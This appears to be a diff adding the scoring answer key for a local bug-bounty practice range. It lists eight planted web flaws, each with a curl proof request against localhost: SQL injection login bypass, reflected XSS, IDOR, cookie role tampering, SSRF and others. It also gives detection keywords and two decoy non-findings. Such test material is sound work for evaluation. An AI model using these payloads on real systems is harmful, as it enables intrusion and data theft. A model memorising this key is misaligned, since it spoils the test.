@@ -1,0 +1,163 @@
+{
+  "range": "bb-gym practice range",
+  "note": "Answer key for scoring only. Do NOT show to the hunter.",
+  "bugs": [
+    {
+      "key": "B1",
+      "class": "idor",
+      "endpoint": "GET /api/orders/<id>",
+      "severity": "High",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+      "proof_request": "curl -s --cookie 'session=1' http://127.0.0.1:7071/api/orders/201  # alice reads bob's order",
+      "impact": "read any user's order (cross-user data); ownership never verified",
+      "detect_signals": [
+        "/api/orders/201",
+        "/api/orders/301",
+        "idor",
+        "bola",
+        "cross-user",
+        "ownership"
+      ]
+    },
+    {
+      "key": "B2",
+      "class": "reflected_xss",
+      "endpoint": "GET /search?q=",
+      "severity": "Medium",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+      "proof_request": "curl -s 'http://127.0.0.1:7071/search?q=<script>alert(1)</script>'",
+      "impact": "attacker-controlled q is reflected unescaped into HTML -> arbitrary JS in victim browser",
+      "detect_signals": [
+        "/search?q=",
+        "<script>alert(1)</script>",
+        "reflected",
+        "xss",
+        "unescaped"
+      ]
+    },
+    {
+      "key": "B3",
+      "class": "sql_injection",
+      "endpoint": "POST /login",
+      "severity": "Critical",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "proof_request": "curl -s -d \"username=admin'-- &password=x\" http://127.0.0.1:7071/login  # auth bypass",
+      "impact": "authentication bypass and DB read via string-formatted SQL; log in as admin without a password",
+      "detect_signals": [
+        "/login",
+        "admin'-- ",
+        "' or '1'='1",
+        "sql injection",
+        "sqli",
+        "auth bypass"
+      ]
+    },
+    {
+      "key": "B4",
+      "class": "broken_access_control",
+      "endpoint": "GET /admin (role cookie)",
+      "severity": "High",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+      "proof_request": "curl -s --cookie 'role=admin' http://127.0.0.1:7071/admin",
+      "impact": "client-supplied role cookie is trusted; setting role=admin escalates any user to admin",
+      "detect_signals": [
+        "role=admin",
+        "role cookie",
+        "privilege escalation",
+        "trusted cookie",
+        "broken access control"
+      ]
+    },
+    {
+      "key": "B5",
+      "class": "bfla",
+      "endpoint": "GET /admin",
+      "severity": "High",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",
+      "proof_request": "curl -s --cookie 'role=admin' http://127.0.0.1:7071/admin  # dumps users + pw_hash",
+      "impact": "admin-only function has no real authorization; reachable by tampering the role cookie (B4), leaks user list + password hashes",
+      "detect_signals": [
+        "/admin",
+        "pw_hash",
+        "user list",
+        "bfla",
+        "function-level",
+        "password hash"
+      ]
+    },
+    {
+      "key": "B6",
+      "class": "ssrf",
+      "endpoint": "GET /fetch?url=",
+      "severity": "High",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N",
+      "proof_request": "curl -s 'http://127.0.0.1:7071/fetch?url=http://127.0.0.1:7071/internal/metadata'",
+      "impact": "server fetches attacker URL; reaches unlinked internal metadata endpoint and returns its secret token",
+      "detect_signals": [
+        "/fetch?url=",
+        "/internal/metadata",
+        "ssrf",
+        "gym-metadata-token",
+        "internal",
+        "server-side request"
+      ]
+    },
+    {
+      "key": "B7",
+      "class": "business_logic",
+      "endpoint": "POST /checkout",
+      "severity": "High",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N",
+      "proof_request": "curl -s -H 'Content-Type: application/json' -d '{\"product_id\":1,\"qty\":-3}' http://127.0.0.1:7071/checkout  # negative total; or send \"price\":0.01",
+      "impact": "trusts client-supplied price and allows negative qty -> attacker-chosen or negative total",
+      "detect_signals": [
+        "/checkout",
+        "negative total",
+        "negative qty",
+        "client price",
+        "price tampering",
+        "business logic"
+      ]
+    },
+    {
+      "key": "B8",
+      "class": "info_disclosure",
+      "endpoint": "GET /debug",
+      "severity": "Medium",
+      "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",
+      "proof_request": "curl -s http://127.0.0.1:7071/debug",
+      "impact": "verbose diagnostics expose secret_key, aws/stripe keys, versions, stack trace",
+      "detect_signals": [
+        "/debug",
+        "secret_key",
+        "aws_access_key_id",
+        "stripe",
+        "info disclosure",
+        "stack trace"
+      ]
+    }
+  ],
+  "traps": [
+    {
+      "key": "T1",
+      "looks_like": "old Apache/2.2.8 Server banner suggests a version-specific vuln",
+      "why_not_a_bug": "version banner only; no exploitable version-specific behavior behind it. Reporting the banner alone is not a finding.",
+      "claim_signals": [
+        "apache/2.2.8 is vulnerable",
+        "apache 2.2.8 cve",
+        "outdated apache version finding",
+        "server banner vulnerability finding"
+      ]
+    },
+    {
+      "key": "T2",
+      "looks_like": "GET /status returns JSON that reads like an internal endpoint (db:connected, debug:false)",
+      "why_not_a_bug": "leaks nothing sensitive (no secrets, hashes, config); an intentionally boring health check.",
+      "claim_signals": [
+        "/status endpoint leaks",
+        "sensitive data in /status",
+        "status endpoint information disclosure finding"
+      ]
+    }
+  ]
+}
